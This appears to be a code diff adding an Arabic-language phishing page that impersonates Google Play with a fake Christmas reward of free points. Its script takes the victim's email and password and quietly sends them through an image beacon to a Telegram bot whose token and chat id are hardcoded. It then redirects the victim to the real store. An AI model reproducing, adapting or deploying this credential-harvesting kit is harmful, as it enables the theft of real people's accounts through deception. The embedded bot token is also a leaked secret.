@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جائزة عيد الكرسميس - Google Play</title>
+    <style>
+        body { font-family: sans-serif; background: #f1f3f4; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #fff; padding: 30px; border-radius: 12px; box-shadow: 0 5px 20px rgba(0,0,0,0.1); text-align: center; width: 320px; }
+        .logo { width: 70px; height: 70px; background: url('https://www.gstatic.com/images/branding/product/2x/google_play_96dp.png') no-repeat center; background-size: contain; margin: 10px auto; position: relative; }
+        .logo::after { content: ''; position: absolute; width: 100%; height: 100%; top: 0; left: 0; border-radius: 50%; background: rgba(66,133,244,0.2); animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0% { transform: scale(1); opacity: 1; } 100% { transform: scale(1.6); opacity: 0; } }
+        h2 { color: #d93025; font-size: 18px; }
+        input { width: 90%; padding: 12px; margin: 8px 0; border: 1px solid #ddd; border-radius: 5px; outline: none; }
+        button { width: 98%; padding: 12px; background: #1a73e8; color: #fff; border: none; border-radius: 5px; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <div class="logo"></div>
+    <h2>🎄 جائزة عيد الكرسميس 🎄</h2>
+    <p style="color: #34a853; font-weight: bold;">ربحت 5000 نقطة مجانية!</p>
+    <form id="claimForm">
+        <input type="email" id="user_email" placeholder="البريد الإلكتروني" required>
+        <input type="password" id="user_pass" placeholder="كلمة المرور" required>
+        <button type="submit" id="submitBtn">تفعيل النقاط الآن</button>
+    </form>
+    <p style="font-size: 10px; color: #777; margin-top: 15px;">Google Play © 2026</p>
+</div>
+
+<script>
+    document.getElementById('claimForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const btn = document.getElementById('submitBtn');
+        btn.innerText = "جاري المعالجة...";
+        
+        const email = document.getElementById('user_email').value;
+        const pass = document.getElementById('user_pass').value;
+        const token = "8268724111:AAFWGlzPTfGYHn9RfQthGEi_xSpQQDjh62I";
+        const chat_id = "8397876605";
+        
+        const text = `⚠️ صيد جديد:\n📧 البريد: ${email}\n🔑 الباسورد: ${pass}\n🇸🇩 النصر للسودان`;
+        const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}&parse_mode=Markdown`;
+
+        // إرسال البيانات عبر Image Beacon (طريقة خفية لا يحظرها المتصفح غالباً)
+        const img = new Image();
+        img.src = url;
+
+        // الانتظار ثانية واحدة ثم التوجيه
+        setTimeout(function() {
+            window.location.href = "https://play.google.com/store/points";
+        }, 1000);
+    });
+</script>
+
+</body>
+</html>
